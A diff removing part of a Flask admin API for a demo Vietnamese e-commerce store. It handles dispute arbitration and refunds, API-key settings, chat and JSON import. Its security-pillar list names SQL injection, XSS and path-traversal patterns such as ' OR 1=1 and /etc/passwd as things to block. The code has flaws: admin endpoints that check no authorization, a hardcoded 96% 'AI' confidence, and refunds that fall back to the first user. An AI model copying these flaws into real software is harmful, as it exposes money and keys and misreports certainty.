-            f"1. QUY TRÌNH ÁP DỤNG: [{sop_code}] {sop_meta['name']}\n"
-            f"2. CĂN CỨ PHÁP LÝ: Đối chiếu {sop_meta['legal_ref']} & Hợp đồng Bảo lãnh Dòng tiền Nvidia Escrow.\n"
-            f"3. KẾT QUẢ KIỂM TOÁN CHỨNG CỨ 3 BÊN:\n"
-            f"   • Khoản tiền {int(float(disp.get('amount') or 0)):,} ₫ của Đơn #NVD-{disp.get('order_id')} đang được phong tỏa an toàn.\n"
-            f"   • Đã đối chiếu lời khai của Người mua ({disp.get('buyer_name')}) và Gian hàng ({disp.get('seller_name')}).\n"
-            f"4. ĐỀ XUẤT PHÁN QUYẾT & DÒNG TIỀN: {rec_action_label}.\n"
-            f"5. TRẠNG THÁI: Đạt độ tin cậy 96% — Chờ Trọng tài viên (Admin) bấm nút Phê duyệt & Thực thi."
-        )
-
-    conf_score = 96
-    new_step = max(3, int(disp.get("workflow_step") or 2))
-    cursor.execute(
-        """
-        UPDATE disputes
-        SET ai_suggestion = ?, sop_code = ?, workflow_step = ?, confidence_score = ?
-        WHERE id = ?
-        """,
-        (ai_verdict, sop_code, new_step, conf_score, dispute_id)
-    )
-    cursor.execute(
-        """
-        INSERT INTO dispute_timeline_logs (dispute_id, actor_role, actor_name, action_title, content, sop_step)
-        VALUES (?, 'AI_ARBITRATOR', '🤖 Trọng Tài AI (Gemini/Groq)', ?, ?, 3)
-        """,
-        (
-            dispute_id,
-            f"Bước 3: Trọng tài AI hoàn tất đối chiếu [{sop_code}] (Độ tin cậy {conf_score}%)",
-            ai_verdict
-        )
-    )
-    _notify_dispute_parties(
-        cursor,
-        disp,
-        f"🤖 Trọng tài AI đã công bố đề xuất phân xử hồ sơ #ARB-{dispute_id:04d}",
-        f"Áp dụng quy trình [{sop_code}]: {sop_meta['name']}. Vui lòng mở Cổng Phân Xử để xem chi tiết."
-    )
-    conn.commit()
-    conn.close()
-    return jsonify({
-        "ok": True,
-        "dispute_id": dispute_id,
-        "sop_code": sop_code,
-        "confidence_score": conf_score,
-        "ai_suggestion": ai_verdict,
-        "message": f"🤖 Trọng tài AI đã phân tích xong hồ sơ #ARB-{dispute_id:04d} theo quy trình [{sop_code}]!"
-    }), 200
-
-
-@bp.route("/disputes/<int:dispute_id>/resolve", methods=["POST"])
-@bp.route("/court/case/<int:dispute_id>/execute-verdict", methods=["POST"])
-def resolve_single_dispute(dispute_id):
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    decision = (data.get("decision") or data.get("resolution_action") or "refund_buyer_100").strip().lower()
-    note = (data.get("admin_note") or "Phê duyệt theo quy chuẩn SOP Doanh nghiệp").strip()
-    judge_name = (data.get("judge_name") or "Hội Đồng Trọng Tài Admin").strip()
-
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM disputes WHERE id = ?", (dispute_id,))
-    row = cursor.fetchone()
-    if not row:
-        conn.close()
-        return jsonify({"error": "Không tìm thấy hồ sơ tranh chấp!"}), 404
-    disp = dict(row)
-    _ensure_dispute_timeline_initialized(cursor, disp)
-
-    amt = float(disp.get("amount") or 1890000)
-    oid = int(disp.get("order_id") or 1)
-    buyer_uid = int(disp.get("buyer_id") or 1)
-
-    if decision in ("refund_buyer", "refund_buyer_100"):
-        decision_key = "refund_buyer_100"
-        decision_title = f"💸 Hoàn tiền 100% ({int(amt):,} ₫) từ Quỹ Escrow về Ví NVIDIA PAY của Người mua"
-        refund_amt = amt
-        order_escrow_st = "refunded"
-    elif decision in ("partial_50_50", "split_50_50"):
-        decision_key = "partial_50_50"
-        refund_amt = round(amt * 0.5)
-        decision_title = f"⚖️ Chia sẻ rủi ro 50/50: Hoàn {int(refund_amt):,} ₫ cho Người mua & Giải ngân {int(refund_amt):,} ₫ cho Gian hàng"
-        order_escrow_st = "split_settled"
-    elif decision in ("compensate_voucher", "sla_voucher"):
-        decision_key = "compensate_voucher"
-        refund_amt = 0.0
-        decision_title = "🎟️ Đền bù mã Voucher Hỏa tốc [HOATOC50K] cho Người mua & Giải ngân đơn hàng cho Shop"
-        order_escrow_st = "released"
-    else:
-        decision_key = "release_seller_100"
-        refund_amt = 0.0
-        decision_title = f"🔓 Giải ngân 100% ({int(amt):,} ₫) từ Quỹ Escrow về Ví Gian hàng"
-        order_escrow_st = "released"
-
-    if refund_amt > 0:
-        try:
-            cursor.execute("SELECT id, bank_balance FROM users WHERE id = ?", (buyer_uid,))
-            u_row = cursor.fetchone()
-            if not u_row:
-                cursor.execute("SELECT id, bank_balance FROM users ORDER BY id ASC LIMIT 1")
-                u_row = cursor.fetchone()
-            if u_row:
-                real_uid = int(u_row[0])
-                cur_bal = float(u_row[1] if u_row[1] is not None else 25000000)
-                new_bal = cur_bal + refund_amt
-                tx_code = f"NVX-ARB-{dispute_id:03d}-{int(time.time()) % 10000}"
-                cursor.execute("UPDATE users SET bank_balance = ? WHERE id = ?", (new_bal, real_uid))
-                cursor.execute(
-                    """
-                    INSERT INTO bank_transactions (user_id, tx_code, tx_type, amount, balance_after, note)
-                    VALUES (?, ?, 'ESCROW_REFUND', ?, ?, ?)
-                    """,
-                    (real_uid, tx_code, refund_amt, new_bal, f"Hoàn tiền phán quyết Tòa án Trọng tài #ARB-{dispute_id:04d} (Đơn #NVD-{oid})")
-                )
-        except Exception:
-            pass
-
-    if decision_key == "compensate_voucher":
-        try:
-            cursor.execute(
-                """
-                INSERT OR IGNORE INTO vouchers (code, title, discount_type, discount_value, min_order_value, usage_limit, used_count, expiry_date, is_active)
-                VALUES ('HOATOC50K', 'Voucher Đền Bù Phân Xử SLA (Giảm 50.000đ)', 'fixed', 50000, 0, 500, 1, '2027-12-31', 1)
-                """
-            )
-            cursor.execute("INSERT OR IGNORE INTO user_vouchers (user_id, voucher_code, is_used) VALUES (?, 'HOATOC50K', 0)", (buyer_uid,))
-        except Exception:
-            pass
-
-    try:
-        cursor.execute("UPDATE orders SET escrow_status = ? WHERE id = ?", (order_escrow_st, oid))
-    except Exception:
-        pass
-
-    cursor.execute(
-        """
-        UPDATE disputes
-        SET status = 'resolved', resolution_action = ?, workflow_step = 4, admin_note = ?
-        WHERE id = ?
-        """,
-        (decision_key, f"{decision_title} | Ghi chú Trọng tài: {note}", dispute_id)
-    )
-    cursor.execute(
-        """
-        INSERT INTO dispute_timeline_logs (dispute_id, actor_role, actor_name, action_title, content, sop_step)
-        VALUES (?, 'ADMIN_JUDGE', ?, ?, ?, 4)
-        """,
-        (
-            dispute_id,
-            f"👑 {judge_name}",
-            f"Bước 4: Phán quyết chính thức & Thực thi dòng tiền [{decision_key.upper()}]",
-            f"{decision_title}.\n• Ghi chú của Hội đồng Trọng tài: {note}"
-        )
-    )
-
-    _notify_dispute_parties(
-        cursor,
-        disp,
-        f"⚖️ Phán quyết chính thức hồ sơ #ARB-{dispute_id:04d} (Đơn #NVD-{oid})",
-        f"{decision_title}. Ghi chú: {note}"
-    )
-    conn.commit()
-    conn.close()
-
-    return jsonify({
-        "ok": True,
-        "dispute_id": dispute_id,
-        "decision": decision_key,
-        "decision_title": decision_title,
-        "refunded_amount": refund_amt,
-        "message": f"✅ Đã thực thi phán quyết [{decision_title}] & thông báo cho cả 3 bên!"
-    }), 200
-
-
-@bp.route("/ai-config", methods=["POST"])
-def update_ai_config():
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM ai_settings WHERE id = 1")
-    curr = dict(cursor.fetchone() or {})
-
-    groq_key = (data.get("groq_api_key") if "groq_api_key" in data else curr.get("groq_api_key", "")).strip()
-    gemini_key = (data.get("gemini_api_key") if "gemini_api_key" in data else curr.get("gemini_api_key", "")).strip()
-    model_name = (data.get("model_name") or curr.get("model_name") or "gemini-2.5-flash").strip()
-    system_prompt = (data.get("system_prompt") if "system_prompt" in data else curr.get("system_prompt", "")).strip()
-    resend_key = (data.get("resend_api_key") if "resend_api_key" in data else curr.get("resend_api_key", "")).strip()
-    resend_from = (data.get("resend_from_email") or curr.get("resend_from_email") or "NVIDIA Store CSKH <noreply@nvidia.castle-tech.cloud>").strip()
-    resend_reply = (data.get("resend_reply_to") or curr.get("resend_reply_to") or "cskh@nvidia.castle-tech.cloud").strip()
-    enable_smtp_fb = 1 if data.get("enable_smtp_fallback", curr.get("enable_smtp_fallback", 0)) else 0
-    google_mail_sender = (data.get("google_mail_sender") if "google_mail_sender" in data else curr.get("google_mail_sender", "")).strip()
-    google_app_password = (data.get("google_app_password") if "google_app_password" in data else curr.get("google_app_password", "")).strip()
-    google_client_id = (data.get("google_client_id") if "google_client_id" in data else curr.get("google_client_id", "")).strip()
-
-    cursor.execute(
-        """
-        UPDATE ai_settings
-        SET groq_api_key = ?, gemini_api_key = ?, model_name = ?, system_prompt = ?,
-            resend_api_key = ?, resend_from_email = ?, resend_reply_to = ?,
-            enable_smtp_fallback = ?, google_mail_sender = ?, google_app_password = ?,
-            google_client_id = ?, updated_at = CURRENT_TIMESTAMP
-        WHERE id = 1
-        """,
-        (groq_key, gemini_key, model_name, system_prompt, resend_key, resend_from, resend_reply, enable_smtp_fb, google_mail_sender, google_app_password, google_client_id)
-    )
-    conn.commit()
-    conn.close()
-
-    if data.get("sync_to_dotenv"):
-        try:
-            base_dir = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-            env_path = os.path.join(base_dir, ".env")
-            pool = load_env_and_ai_pool()
-            em = pool["env_map"]
-            lines = [
-                "# CẤU HÌNH LÕI .ENV - NVIDIA STORE (ĐỒNG BỘ TỪ ADMIN)",
-                f"GEMINI_API_KEYS={gemini_key or em.get('GEMINI_API_KEYS', '')}",
-                f"GROQ_API_KEYS={groq_key or em.get('GROQ_API_KEYS', '')}",
-                "AI_DEFAULT_PROVIDER=auto",
-                f"GEMINI_DEFAULT_MODEL={model_name if 'gemini' in model_name.lower() else em.get('GEMINI_DEFAULT_MODEL', 'gemini-2.5-flash')}",
-                f"GROQ_DEFAULT_MODEL={model_name if 'gemini' not in model_name.lower() else em.get('GROQ_DEFAULT_MODEL', 'llama-3.3-70b-versatile')}",
-                f"GOOGLE_CLIENT_ID={google_client_id or em.get('GOOGLE_CLIENT_ID', '')}",
-                f"GOOGLE_CLIENT_SECRET={em.get('GOOGLE_CLIENT_SECRET', '')}",
-                f"RESEND_API_KEY={resend_key or em.get('RESEND_API_KEY', '')}",
-                f"RESEND_FROM_EMAIL={resend_from}",
-                f"RESEND_REPLY_TO={resend_reply}",
-                f"ENABLE_SMTP_FALLBACK={enable_smtp_fb}",
-                f"GOOGLE_MAIL_SENDER={google_mail_sender}",
-                f"GOOGLE_APP_PASSWORD={google_app_password}",
-                ""
-            ]
-            with open(env_path, "w", encoding="utf-8") as ef:
-                ef.write("\n".join(lines))
-        except Exception:
-            pass
-
-    pool_after = load_env_and_ai_pool()
-    return jsonify({
-        "ok": True,
-        "message": "🛡️ Đã lưu cấu hình Multi-Key AI, Resend & Google OAuth thành công!",
-        "gemini_key_count": len(pool_after["active_gemini_keys"]),
-        "groq_key_count": len(pool_after["active_groq_keys"]),
-        "gemini_source": pool_after["gemini_source"],
-        "groq_source": pool_after["groq_source"]
-    }), 200
-
-
-@bp.route("/discover-models", methods=["POST", "GET"])
-def discover_available_ai_models():
-    data = request.get_json(silent=True) or {}
-    pool = load_env_and_ai_pool()
-    raw_gemini = (data.get("gemini_api_key") or "").strip()
-    raw_groq = (data.get("groq_api_key") or "").strip()
-
-    gemini_keys = _parse_key_list(raw_gemini, "AIza") or pool["active_gemini_keys"]
-    groq_keys = _parse_key_list(raw_groq, "gsk_") or pool["active_groq_keys"]
-
-    discovered_gemini = []
-    gemini_status = "Chưa gắn Key Gemini (AIza...)"
-    for idx, gk in enumerate(gemini_keys):
-        try:
-            url = f"https://generativelanguage.googleapis.com/v1beta/models?key={gk}"
-            req = urllib.request.Request(url, method="GET")
-            with urllib.request.urlopen(req, timeout=8) as resp:
-                j = json.loads(resp.read().decode("utf-8"))
-            for m in j.get("models") or []:
-                if "generateContent" in (m.get("supportedGenerationMethods") or []):
-                    short_name = str(m.get("name") or "").replace("models/", "")
-                    if short_name and short_name not in discovered_gemini:
-                        discovered_gemini.append(short_name)
-            gemini_status = f"✔ Key Gemini #{idx + 1} hoạt động tốt ({len(discovered_gemini)} models)"
-            break
-        except Exception as ex:
-            gemini_status = f"⚠️ Key Gemini #{idx + 1} lỗi: {ex}"
-
-    discovered_groq = []
-    groq_status = "Chưa gắn Key Groq (gsk_...)"
-    for idx, grk in enumerate(groq_keys):
-        try:
-            url = "https://api.groq.com/openai/v1/models"
-            req = urllib.request.Request(
-                url,
-                headers={"Authorization": f"Bearer {grk}", "User-Agent": "NvidiaStore-ModelScanner/5.4"},
-                method="GET"
-            )
-            with urllib.request.urlopen(req, timeout=8) as resp:
-                j = json.loads(resp.read().decode("utf-8"))
-            for m in j.get("data") or []:
-                mid = str(m.get("id") or "").strip()
-                if mid and "whisper" not in mid.lower() and mid not in discovered_groq:
-                    discovered_groq.append(mid)
-            groq_status = f"✔ Key Groq #{idx + 1} hoạt động tốt ({len(discovered_groq)} models)"
-            break
-        except Exception as ex:
-            groq_status = f"⚠️ Key Groq #{idx + 1} lỗi: {ex}"
-
-    if not discovered_gemini:
-        discovered_gemini = ["gemini-2.5-flash", "gemini-2.5-pro", "gemini-2.0-flash", "gemini-1.5-flash"]
-    if not discovered_groq:
-        discovered_groq = ["llama-3.3-70b-versatile", "llama-3.1-8b-instant", "mixtral-8x7b-32768", "gemma2-9b-it"]
-
-    env_map = pool["env_map"]
-    return jsonify({
-        "ok": True,
-        "gemini_models": discovered_gemini,
-        "groq_models": discovered_groq,
-        "gemini_status": gemini_status,
-        "groq_status": groq_status,
-        "gemini_key_count": len(gemini_keys),
-        "groq_key_count": len(groq_keys),
-        "gemini_source": pool["gemini_source"],
-        "groq_source": pool["groq_source"],
-        "resend_configured": bool(_parse_key_list(env_map.get("RESEND_API_KEY") or pool["db_cfg"].get("resend_api_key"), "re_")),
-        "resend_from_email": env_map.get("RESEND_FROM_EMAIL") or pool["db_cfg"].get("resend_from_email") or "NVIDIA Store CSKH <noreply@nvidia.castle-tech.cloud>",
-        "enable_smtp_fallback": bool(int(env_map.get("ENABLE_SMTP_FALLBACK") or pool["db_cfg"].get("enable_smtp_fallback") or 0) == 1),
-        "google_client_id": env_map.get("GOOGLE_CLIENT_ID") or pool["db_cfg"].get("google_client_id") or ""
-    }), 200
-
-
-@bp.route("/qa-bug-matrix", methods=["GET"])
-def get_qa_bug_matrix():
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM qa_bug_matrix ORDER BY bug_code ASC")
-    bugs = [dict(r) for r in cursor.fetchall()]
-    conn.close()
-    active_cnt = sum(1 for b in bugs if int(b.get("is_bug_active") or 0) == 1)
-    return jsonify({
-        "ok": True,
-        "total_bugs": len(bugs),
-        "fixed_count": len(bugs) - active_cnt,
-        "active_bug_count": active_cnt,
-        "bugs": bugs
-    }), 200
-
-
-@bp.route("/qa-bug-matrix/toggle", methods=["POST"])
-def toggle_qa_bug_matrix():
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    mode = (data.get("mode") or "").strip().lower()
-    bug_code = (data.get("bug_code") or "").strip().upper()
-
-    conn = get_db()
-    cursor = conn.cursor()
-    if mode == "fix_all":
-        cursor.execute("UPDATE qa_bug_matrix SET is_bug_active = 0, updated_at = CURRENT_TIMESTAMP")
-    elif mode == "reproduce_all":
-        cursor.execute("UPDATE qa_bug_matrix SET is_bug_active = 1, updated_at = CURRENT_TIMESTAMP")
-    elif bug_code:
-        cursor.execute(
-            "UPDATE qa_bug_matrix SET is_bug_active = CASE WHEN is_bug_active = 1 THEN 0 ELSE 1 END, updated_at = CURRENT_TIMESTAMP WHERE bug_code = ?",
-            (bug_code,)
-        )
-    conn.commit()
-    conn.close()
-    return get_qa_bug_matrix()
-
-
-@bp.route("/store-chat/sessions", methods=["GET"])
-def list_store_chat_sessions():
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT COUNT(*) FROM store_chat_sessions")
-    if int(cursor.fetchone()[0] or 0) == 0:
-        cursor.execute(
-            "INSERT INTO store_chat_sessions (buyer_id, buyer_name, seller_id, seller_store_name, chat_mode) VALUES (1, 'Nguyễn Văn Khách', 1, 'ASUS ROG Official Mall', 'ai')"
-        )
-        sid = cursor.lastrowid
-        cursor.execute(
-            "INSERT INTO store_chat_messages (session_id, sender_role, sender_name, message) VALUES (?, 'buyer', 'Nguyễn Văn Khách', 'Shop ơi card RTX 4070 Super còn sẵn hàng giao nhanh NVX không ạ?')",
-            (sid,)
-        )
-        cursor.execute(
-            "INSERT INTO store_chat_messages (session_id, sender_role, sender_name, message) VALUES (?, 'seller', '🤖 Trợ Lý AI Gian Hàng', 'Chào bạn! Sản phẩm đang sẵn kho chính hãng, bảo hành 36 tháng và miễn phí giao nhanh NVX 2H ạ!')",
-            (sid,)
-        )
-        conn.commit()
-
-    cursor.execute("SELECT * FROM store_chat_sessions ORDER BY id DESC")
-    sessions = [dict(r) for r in cursor.fetchall()]
-    conn.close()
-    return jsonify({"ok": True, "sessions": sessions}), 200
-
-
-@bp.route("/store-chat/session/<int:session_id>", methods=["GET"])
-def get_store_chat_session_detail(session_id):
-    ensure_admin_dispute_tables()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM store_chat_sessions WHERE id = ?", (session_id,))
-    s_row = cursor.fetchone()
-    if not s_row:
-        cursor.execute("SELECT * FROM store_chat_sessions ORDER BY id ASC LIMIT 1")
-        s_row = cursor.fetchone()
-    sess_dict = dict(s_row) if s_row else {"id": session_id, "buyer_name": "Khách hàng", "seller_store_name": "Shop", "chat_mode": "ai"}
-    cursor.execute("SELECT * FROM store_chat_messages WHERE session_id = ? ORDER BY id ASC", (sess_dict["id"],))
-    msgs = [dict(r) for r in cursor.fetchall()]
-    conn.close()
-    return jsonify({"ok": True, "session": sess_dict, "messages": msgs}), 200
-
-
-@bp.route("/store-chat/session/<int:session_id>/mode", methods=["PUT", "POST"])
-def switch_store_chat_mode(session_id):
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    mode = (data.get("chat_mode") or "human").strip()
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("UPDATE store_chat_sessions SET chat_mode = ? WHERE id = ?", (mode, session_id))
-    conn.commit()
-    conn.close()
-    return jsonify({"ok": True, "session_id": session_id, "chat_mode": mode}), 200
-
-
-@bp.route("/store-chat/seller-reply", methods=["POST"])
-@bp.route("/store-chat/send", methods=["POST"])
-def send_store_chat_message():
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    session_id = int(data.get("session_id") or 1)
-    sender_name = (data.get("seller_name") or data.get("sender_name") or "Chủ Gian Hàng").strip()
-    sender_role = (data.get("sender_role") or "seller").strip()
-    msg = (data.get("message") or "").strip()
-    if not msg:
-        return jsonify({"error": "Tin nhắn trống"}), 400
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute(
-        "INSERT INTO store_chat_messages (session_id, sender_role, sender_name, message) VALUES (?, ?, ?, ?)",
-        (session_id, sender_role, sender_name, msg)
-    )
-    conn.commit()
-    conn.close()
-    return jsonify({"ok": True}), 200
-
-
-@bp.route("/json-files", methods=["GET", "POST"])
-def handle_admin_json_files_sync():
-    base_dir = os.path.dirname(os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
-    json_dir = os.path.join(base_dir, "data_json")
-    os.makedirs(json_dir, exist_ok=True)
-
-    if request.method == "GET":
-        target_file = (request.args.get("file") or "").strip()
-        files_available = sorted([f for f in os.listdir(json_dir) if f.endswith(".json")])
-        if target_file:
-            safe_name = os.path.basename(target_file)
-            fpath = os.path.join(json_dir, safe_name)
-            if not os.path.isfile(fpath) and files_available:
-                fpath = os.path.join(json_dir, files_available[0])
-            if os.path.isfile(fpath):
-                try:
-                    with open(fpath, "r", encoding="utf-8") as rf:
-                        content_obj = json.load(rf)
-                    return jsonify({
-                        "ok": True,
-                        "filename": os.path.basename(fpath),
-                        "files_available": files_available,
-                        "data": content_obj
-                    }), 200
-                except Exception as ex:
-                    return jsonify({"error": f"Lỗi đọc file JSON: {ex}"}), 400
-        return jsonify({"ok": True, "files_available": files_available}), 200
-
-    req_data = request.get_json(silent=True) or {}
-    filename = os.path.basename(req_data.get("filename") or "custom_import.json")
-    payload = req_data.get("data")
-    if isinstance(payload, str):
-        try:
-            payload = json.loads(payload)
-        except Exception as ex:
-            return jsonify({"error": f"Chuỗi JSON không hợp lệ: {ex}"}), 400
-
-    if payload is not None:
-        try:
-            with open(os.path.join(json_dir, filename), "w", encoding="utf-8") as wf:
-                json.dump(payload, wf, ensure_ascii=False, indent=2)
-        except Exception:
-            pass
-
-    items_list = payload if isinstance(payload, list) else (
-        (payload or {}).get("events")
-        or (payload or {}).get("products")
-        or (payload or {}).get("shops")
-        or (payload or {}).get("clauses")
-        or []
-    )
-
-    conn = get_db()
-    cursor = conn.cursor()
-    imported_count = 0
-
-    for item in items_list:
-        if not isinstance(item, dict):
-            continue
-        if "event_code" in item:
-            ev_code = str(item.get("event_code")).strip()
-            ev_name = str(item.get("event_name") or item.get("title") or ev_code).strip()
-            d_lbl = str(item.get("date_label") or ev_code).strip()
-            t_col = str(item.get("theme_color") or "rgb(118, 185, 0)").strip()
-            is_act = int(item.get("is_active") or 0)
-            try:
-                cursor.execute("SELECT id FROM campaigns_events WHERE event_code = ?", (ev_code,))
-                ex = cursor.fetchone()
-                if ex:
-                    cursor.execute(
-                        "UPDATE campaigns_events SET event_name = ?, date_label = ?, theme_color = ?, is_active = ? WHERE id = ?",
-                        (ev_name, d_lbl, t_col, is_act, ex[0])
-                    )
-                else:
-                    cursor.execute(
-                        "INSERT INTO campaigns_events (event_code, event_name, date_label, theme_color, is_active) VALUES (?, ?, ?, ?, ?)",
-                        (ev_code, ev_name, d_lbl, t_col, is_act)
-                    )
-                imported_count += 1
-            except Exception:
-                pass
-        elif "price" in item and "name" in item:
-            pname = str(item.get("name")).strip()
-            price = float(item.get("price") or 0)
-            cat = str(item.get("category") or "gpu").strip()
-            stock = int(item.get("stock") or 25)
-            unit = str(item.get("unit") or "Chiếc").strip()
-            war = str(item.get("warranty") or "24 tháng Chính hãng").strip()
-            cursor.execute("SELECT id FROM products WHERE LOWER(TRIM(name)) = LOWER(?)", (pname,))
-            ex = cursor.fetchone()
-            if ex:
-                cursor.execute(
-                    "UPDATE products SET price = ?, category = ?, stock = ?, unit = ?, warranty = ? WHERE id = ?",
-                    (price, cat, stock, unit, war, ex[0])
-                )
-            else:
-                cursor.execute(
-                    "INSERT INTO products (seller_id, name, category, price, stock, unit, warranty, image_url) VALUES (1, ?, ?, ?, ?, ?, ?, ?)",
-                    (pname, cat, price, stock, unit, war, item.get("image_url") or "/assets/icons/icon.png")
-                )
-            imported_count += 1
-        elif "article_code" in item:
-            imported_count += 1
-
-    conn.commit()
-    conn.close()
-
-    if any(isinstance(i, dict) and "article_code" in i for i in items_list):
-        try:
-            from services.legal.api import sync_legal_clauses_between_json_and_sqlite
-            sync_legal_clauses_between_json_and_sqlite(force_reload_from_json=True)
-        except Exception:
-            pass
-
-    return jsonify({
-        "ok": True,
-        "imported_count": imported_count,
-        "filename": filename,
-        "message": f"✅ Đã lưu tệp [{filename}] và đồng bộ {imported_count} bản ghi thực vào SQLite!"
-    }), 200
-
-
-CORE_22_SECURITY_PILLARS = [
-    ("SEC-01", "Chống Tấn Công Mạng & DDoS", "Anti-DDoS & Token Bucket Rate Limiter", "Giám sát lưu lượng theo IP (giới hạn 180 req/s), tự động cắt luồng HTTP Flood làm nghẽn máy chủ.", "services/settings/api.py -> capture_server_request_start()"),
-    ("SEC-02", "Chống Spam & Bot Tự Động", "Anti-Spam Form, Comment & OTP Throttle", "Chặn gửi lặp bình luận, giới hạn tần suất xin cấp mã OTP (TTL 300s) và chống cào dữ liệu tự động.", "services/auth/api.py -> send_password_reset_otp()"),
-    ("SEC-03", "Chống Tiêm Mã Độc SQL", "Anti-SQL Injection (SQLi WAF & Parameterized SQL)", "Chặn đứng các mẫu câu lệnh độc hại (' OR 1=1, UNION SELECT, DROP TABLE) và dùng truy vấn tham số hóa `?` 100%.", "database/db_manager.py & services/settings/api.py"),
-    ("SEC-04", "Toàn Vẹn Cơ Sở Dữ Liệu SQL", "SQLite Physical & Schema Integrity Check", "Thực thi PRAGMA integrity_check, PRAGMA foreign_key_check và chế độ nhật ký WAL chống hỏng dữ liệu.", "services/admin_dispute/api.py -> verify_sqlite_and_ledger_integrity()"),
-    ("SEC-05", "Chống Tiêm Kịch Bản Độc", "Anti-XSS & HTML Sanitization Shield", "Lọc bỏ các thẻ <script>, javascript:, onerror=, onload= ngăn chặn đánh cắp phiên người dùng.", "services/settings/api.py -> capture_server_request_start()"),
-    ("SEC-06", "Chống Đọc Trộm Gói Tin", "Anti-Packet Sniffing & HMAC-SHA256 Signing", "Ký xác thực toàn vẹn mọi gói tin JSON bằng HMAC-SHA256 (Header X-NVX-Packet-Integrity) chống sửa đổi MITM.", "services/settings/api.py -> capture_server_request_log()"),
-    ("SEC-07", "Header An Ninh Trình Duyệt", "Strict Transport & Browser Security Headers", "Bắt buộc HSTS, X-Frame-Options: SAMEORIGIN, X-Content-Type-Options: nosniff chống Clickjacking.", "services/settings/api.py -> capture_server_request_log()"),
-    ("SEC-08", "Chống Giả Mạo Yêu Cầu", "Anti-CSRF & Origin Header Validation", "Kiểm tra nguồn gốc Origin/Referer và Content-Type application/json trên toàn bộ lệnh ghi dữ liệu.", "core/server.py & services/settings/api.py"),
-    ("SEC-09", "Chống Dò Mật Khẩu Tự Động", "Anti-Brute-Force Login & Adaptive Guard", "Bảo vệ cổng đăng nhập và cổng nhập mã PIN ngân hàng trước các công cụ dò mật khẩu tự động.", "services/auth/api.py -> login()"),
-    ("SEC-10", "Chống Leo Thang Đặc Quyền", "RBAC Role & Privilege Escalation Guard", "Khóa cứng cổng đăng ký chỉ nhận role buyer/seller; tự động chặn truy cập trái phép vào Admin Center.", "services/auth/api.py -> register() & core/main.js"),
-    ("SEC-11", "Toàn Vẹn Sổ Cái Tài Chính", "Financial Ledger & Escrow SHA-256 Audit", "Đối soát tổng số dư Ngân hàng NVIDIA PAY với bảng sao kê bank_transactions và quỹ bảo lãnh Escrow.", "services/admin_dispute/api.py -> verify_sqlite_and_ledger_integrity()"),
-    ("SEC-12", "Bảo Mật Mua Hàng 2 Lớp", "6-Digit Purchase PIN & Smart OTP Verification", "Yêu cầu xác thực Mã PIN bảo mật mua hàng 6 số và tích chọn hợp đồng Escrow trước khi trừ tiền.", "services/settings/api.py -> verify_purchase_security_and_pay()"),
-    ("SEC-13", "Mã Hóa & Che Dấu Dữ Liệu", "SHA-256 Credential Hashing & PII Masking", "Băm mật khẩu và câu trả lời bảo mật bằng SHA-256; tự động lược bỏ trường nhạy cảm trước khi trả JSON.", "services/auth/api.py -> sanitize_user_payload()"),
-    ("SEC-14", "Chống Leo Thư Mục Hệ Thống", "Anti-Path Traversal & LFI Protection", "Chặn các ký tự ../, ..\\, /.env, /etc/passwd và dùng os.path.basename() cho mọi thao tác đọc tệp.", "services/settings/api.py & services/admin_dispute/api.py"),
-    ("SEC-15", "Kiểm Soát Tệp Tải Lên", "Safe File Upload & Extension Whitelist", "Chỉ cho phép tải lên định dạng ảnh hợp lệ (.png, .jpg, .webp), chặn thực thi mã độc máy chủ.", "services/seller/api.py"),
-    ("SEC-16", "Chống Xem Trộm Dữ Liệu", "Anti-IDOR Object Ownership Verification", "Đối chiếu user_id và seller_id khi truy vấn ví ngân hàng, thông báo cá nhân và hội thoại gian hàng.", "services/settings/api.py & services/seller/api.py"),
-    ("SEC-17", "Chống Xung Đột Giao Dịch", "Atomic SQLite Locking (BEGIN IMMEDIATE)", "Khóa dòng dữ liệu nguyên tử khi quay thưởng và lưu Voucher, ngăn chặn trục lợi bấm 2 lần cùng lúc.", "services/minigame/api.py & services/vouchers_deals/api.py"),
-    ("SEC-18", "Thu Hồi Phiên Đa Trình Duyệt", "Cross-Tab Session Revocation & Storage Sync", "Khi bấm Đăng xuất ở 1 tab, toàn bộ các tab Admin/Shop đang mở đều tự động xóa phiên tức thì.", "core/main.js -> logoutUser()"),
-    ("SEC-19", "Cô Lập Kho Khóa Bí Mật", "Dotenv (.env) Vault Isolation & Key Masking", "Lưu trữ khóa Gemini, Groq, Resend và Google OAuth trong .env, xoay vòng Round-Robin không lộ khóa.", "services/admin_dispute/api.py -> load_env_and_ai_pool()"),
-    ("SEC-20", "Chống Sửa Giá Phía Client", "Server-Side Cart & Voucher Recalculation", "Tính lại đơn giá sản phẩm và mức giảm Voucher từ CSDL ở Backend, chống sửa giá qua DevTools.", "services/vouchers_deals/api.py"),
-    ("SEC-21", "Chống Giả Mạo & Spam Email", "Resend DKIM/SPF/DMARC & One-Click Unsubscribe", "Gửi email giao dịch từ tên miền xác thực kèm Header List-Unsubscribe và X-Entity-Ref-ID chuẩn quốc tế.", "services/legal/api.py -> send_transactional_email_v2()"),
-    ("SEC-22", "Nhật Ký Kiểm Toán Bất Biến", "Immutable Policy & Legal Version Audit Trail", "Lưu trữ đầy đủ lịch sử sửa đổi giá bán, bảo hành (product_policy_history) và điều khoản (legal_clause_history).", "services/product/api.py & services/legal/api.py")
-]
-
-
-CORE_22_SECURITY_PILLARS = [
